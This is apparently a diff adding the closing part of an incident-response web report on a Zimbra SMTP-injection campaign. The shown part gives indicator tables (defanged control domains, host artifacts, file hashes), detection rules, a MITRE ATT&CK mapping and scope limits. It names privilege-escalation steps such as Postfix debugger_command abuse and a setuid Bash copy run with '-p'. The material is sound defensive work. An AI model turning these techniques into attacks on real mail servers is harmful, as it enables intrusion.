+                                ['<code>musiccorner[.]site</code>','443','Primary ScanControl control route','Embedded in the agent configuration.'],
+                                ['<code>marketzone[.]website</code>','443','Fallback ScanControl control route','Embedded in the agent configuration.'],
+                                ['<code>broker[.]hivemq[.]com</code>','1883','MQTT rendezvous broker','Embedded public broker entry.'],
+                                ['<code>broker[.]emqx[.]io</code>','1883','MQTT rendezvous broker','Embedded public broker entry.'],
+                                ['<code>test[.]mosquitto[.]org</code>','1883','MQTT rendezvous broker','Embedded public broker entry.'],
+                            ]} />
+                            </SubSection>
+
+                            <SubSection title="Host Artifacts">
+                            <ReportTable compact headers={['Artifact','Type','Evidence / context']} rows={[
+                                ['<code>/opt/zimbra/.rbash</code>','Setuid rootdoor','Copy of Bash created with mode 4755 and later invoked with <code>-p</code> to preserve root privileges.'],
+                                ['<code>/dev/shm/dbg.sh</code>','Temporary privilege-escalation script','Configured as Postfix’s debugger command and deleted after the escalation attempt.'],
+                                ['<code>/dev/shm/.rc2out</code>','Temporary recon output','Stores post-exploitation discovery output before each line is sent through an HTTP callback.'],
+                                ['<code>/opt/scancontrol-agent/scan-agent</code>','ScanControl agent','Persistent static Go executable installed by the campaign.'],
+                                ['<code>/opt/scancontrol-agent/runtime/</code>','Private scanning runtime','Contains bundled Nmap, Masscan, libraries, NSE scripts and supporting data.'],
+                                ['<code>/var/lib/scancontrol-agent/</code>','Agent state directory','Stores identity, configuration state and queued reports.'],
+                                ['<code>/var/lib/scancontrol-agent/spool/</code>','Result queue','Durable JSON queue for reports that have not yet reached the control service.'],
+                                ['<code>*.running.json</code>','In-progress report artifact','The agent renames a queued report while attempting delivery.'],
+                                ['<code>fmwud.service</code>','systemd persistence','Masqueraded service name used for the ScanControl agent.'],
+                                ['<code>/etc/systemd/system/fmwud.service</code>','systemd unit path','Starts the agent after network availability and restarts it after failure.'],
+                                ['<code>/etc/init.d/scag</code>','SysV persistence','Legacy service script used on hosts without systemd.'],
+                                ['<code>/etc/rc2.d/S99scag</code> through <code>/etc/rc5.d/S99scag</code>','SysV startup links','Starts the legacy agent wrapper during normal multi-user runlevels.'],
+                            ]} />
+                            </SubSection>
+
+                            <SubSection title="File Indicators">
+                            <ReportTable compact headers={['File','SHA-256','Role','Evidence / context']} rows={[
+                                ['<code>scan-agent</code>','<code>d348f0c99bf6abe6efdbeb83ee93d722ec06f72d317cf15e7f8d8f1847107d02</code>','ScanControl root agent','Stripped, statically linked x86-64 Go executable recovered from the complete installer.'],
+                                ['<code>install.sh</code>','<code>18e41d889ce969404a62e9ad926c2dc9ced607bc73adbc2ea9a4c57208737419</code>','ScanControl installer','Deploys the agent, private scanner runtime, service and update logic.'],
+                                ['<code>sai.part.aa</code> through <code>sai.part.ah</code>','<code>adc2c9fd4fe6b1e76403d23fe269c825bf5abcd023e0ff0d88873de8dcfd159d</code>','Reassembled self-extracting installer','Hash of the eight complete chunks concatenated in order.'],
+                                ['<code>evil.so</code>','<code>2310913fbb5e3a4f3504d289cb8c1467c6fb9d46f432948bfc7b444c7fc7584b</code>','Alternate privilege-escalation module','Malicious LDAP module used by the campaign’s fallback root path.'],
+                            ]} />
+                            <p className="ir-p">These hashes were calculated locally from the preserved evidence. No file or hash was submitted to a public scanner, and no raw sample is linked.</p>
+                            </SubSection>
+                        </ReportSection>
+
+                        <ReportSection id="detections" title="Detections" icon="Shield">
+                            <ReportTable compact headers={['Detection opportunity','What to look for','Data sources']} rows={[
+                                ['Zimbra SMTP injection','Zimbra log entries containing <code>Service status change:</code> inside an SMTP recipient. Prioritize shell substitutions such as <code>$(...)</code>, pipes, redirects and Base64 shell wrappers.','Zimbra and Postfix mail logs'],
+                                ['Postfix debugger abuse','The <code>zimbra</code> account running <code>postconf -e debugger_command=</code>, changing pickup to <code>pickup -D</code>, or reloading Postfix outside maintenance.','auditd EXECVE, sudo logs, EDR process telemetry'],
+                                ['Setuid shell creation','A shell copied below <code>/opt/zimbra</code>, creation of <code>/opt/zimbra/.rbash</code>, or a shell receiving mode 4755.','auditd PATH and CHMOD records, file-integrity monitoring, setuid-file inventories'],
+                                ['Service-account to root execution','<code>.rbash -p -c</code>, Python calling <code>setuid(0)</code> and <code>setgid(0)</code>, or the <code>zimbra</code> account spawning root-owned installer activity.','auditd, EDR process ancestry, sudo logs'],
+                                ['Masqueraded persistence','<code>fmwud.service</code>, <code>/etc/init.d/scag</code>, <code>S99scag</code> links, or restart loops launching <code>/opt/scancontrol-agent/scan-agent</code>.','systemd journal, service inventories, file-integrity monitoring, process command lines'],
+                                ['ScanControl files and scanner permissions','Creation of <code>/opt/scancontrol-agent</code>, <code>/var/lib/scancontrol-agent</code>, spool files ending in <code>.running.json</code>, or <code>setcap cap_net_raw,cap_net_admin</code> on a nonstandard Masscan binary.','auditd, file metadata and capability inventories'],
+                                ['ScanControl HTTPS API','Mail servers requesting <code>/api/agents/register</code>, <code>/api/agent/heartbeat</code>, <code>/api/agent/poll</code>, <code>/api/agent/report</code> or <code>/api/agent/update</code>.','TLS inspection, proxy logs, endpoint network telemetry'],
+                                ['Campaign callback paths','Outbound HTTP requests beginning with <code>/rep-RBOK-</code>, <code>/inst-active-</code>, <code>/inst-inactive-</code>, <code>/rc-</code> or <code>/rc2-</code>.','Proxy, firewall, Zeek HTTP and web server logs'],
+                                ['Cleanup callbacks and file deletion','Outbound requests beginning with <code>/clean-</code>, combined with deletion bursts under <code>/dev/shm</code> and <code>/tmp</code>.','Proxy or Zeek HTTP logs, auditd unlink records, file-integrity telemetry'],
+                                ['Unexpected MQTT from a mail server','TCP 1883 connections from a Zimbra server to public MQTT brokers, especially near new HTTPS traffic to the listed ScanControl domains.','DNS, firewall, proxy and network-flow telemetry'],
+                            ]} />
+                        </ReportSection>
+
+                        <ReportSection id="appendix-attack" title="MITRE ATT&CK" icon="Crosshair">
+                            <ReportTable compact headers={['Tactic','ID','Technique','Evidence']} rows={[
+                                ['Initial Access','T1190','Exploit Public-Facing Application','Crafted SMTP recipients were sent at scale. Rootdoor callbacks corroborate execution on a subset.'],
+                                ['Execution','T1059.004','Command and Scripting Interpreter: Unix Shell','The injected payload uses shell substitution and the campaign runs sh and Bash scripts.'],
+                                ['Command and Control','T1105','Ingress Tool Transfer','Target-side curl and wget fetch the root script, install wrappers and agent chunks.'],
+                                ['Privilege Escalation','T1548.003','Abuse Elevation Control Mechanism: Sudo and Sudo Caching','The Zimbra account abuses passwordless sudo for Postfix and an alternate LDAP-daemon path.'],
+                                ['Privilege Escalation, Persistence','T1548.001','Abuse Elevation Control Mechanism: Setuid and Setgid','The script creates a setuid-root Bash copy and invokes it with <code>-p</code>.'],
+                                ['Persistence','T1543.002','Create or Modify System Process: Systemd Service','The installer deploys the agent as <code>fmwud.service</code>, and active callbacks check this service.'],
+                                ['Persistence','T1037.004','Boot or Logon Initialization Scripts: RC Scripts','The legacy installer creates <code>/etc/init.d/scag</code> and rc2 through rc5 startup links.'],
+                                ['Command and Control','T1071.001','Application Layer Protocol: Web Protocols','The agent registers, sends heartbeats, polls for tasks and reports results through HTTPS API paths.'],
+                                ['Command and Control','T1105','Ingress Tool Transfer','The agent update handler downloads a new package and verifies its size and checksum before activation.'],
+                                ['Discovery','T1082','System Information Discovery','The root script gathers architecture, init, operating-system, hostname and interpreter details.'],
+                                ['Discovery','T1049','System Network Connections Discovery','The post-exploitation recon scripts collect listening sockets with <code>ss</code> and <code>netstat</code>.'],
+                                ['Discovery','T1057','Process Discovery','The larger recon script records the running process list.'],
+                                ['Discovery','T1087.001','Account Discovery: Local Account','The recon script extracts local accounts that have login shells.'],
+                                ['Discovery','T1083','File and Directory Discovery','The scripts enumerate selected directories and home-directory contents.'],
+                                ['Defense Evasion','T1070.004','Indicator Removal: File Deletion','Cleanup scripts delete temporary exploit and installer artifacts while retaining persistence.'],
+                            ]} />
+                            <p className="ir-p">Web-shell spray, SSH authorized-key changes, application-account creation and DNS exfiltration exist in the exploit source as optional modes. I excluded them from the observed table because no result telemetry proves they ran in this campaign.</p>
+                        </ReportSection>
+
+                        <ReportSection id="scope" title="Scope" icon="AlertOctagon">
+                            <ul style={{paddingLeft:'20px',margin:'0'}}>
+                                <li className="ir-li">Read-only analysis of 140 collected entries and a statically reconstructed full installer. Nothing was executed or made executable, and no infrastructure was contacted.</li>
+                                <li className="ir-li">The report conceals every victim identity. It publishes aggregate campaign counts only and does not translate callback IPs or hostname strings into organizations.</li>
+                                <li className="ir-li">Secrets, enrollment material, MQTT keys, private keys and certificates are present in the agent and are not reproduced.</li>
+                                <li className="ir-li">Successful SMTP delivery, successful rootdoor creation and successful active-agent checks are separate evidence states. The report does not treat one as proof of the next.</li>
+                                <li className="ir-li">Not established: ScanControl remote-shell tasking, ScanControl scanning, brute-force activity, mailbox access, credential theft, lateral movement, victim count by organization, or actor identity.</li>
+                                <li className="ir-li">The callback logs contain overlapping rotations and repeated requests. Counts use exact event deduplication across the live log and preserved backups.</li>
+                                <li className="ir-li">One declared partial file has a local prefix-hash mismatch against its manifest entry. The report relies on the eight complete installer chunks, whose sizes and manifest hashes validate.</li>
+                                <li className="ir-li">Time is presented relatively. Exact victim timestamps are intentionally withheld.</li>
+                            </ul>
+                        </ReportSection>
+
+                        <div className="soc-ft"><a href="#" style={{color:'var(--soc-ink3)',textDecoration:'none',marginRight:'16px'}}>↑ Back to top</a><a href="/reports/" style={{color:'var(--soc-ink3)',textDecoration:'none'}}>← All Reports</a><span style={{margin:'0 16px',color:'var(--soc-line2)'}}>|</span>SOC · REPORTS · CHICKEN0248</div>
+                    </main>
+                </div>
+            );
+        };
+        ReactDOM.createRoot(document.getElementById('root')).render(<App />);
+    </script>
+</body>
+</html>
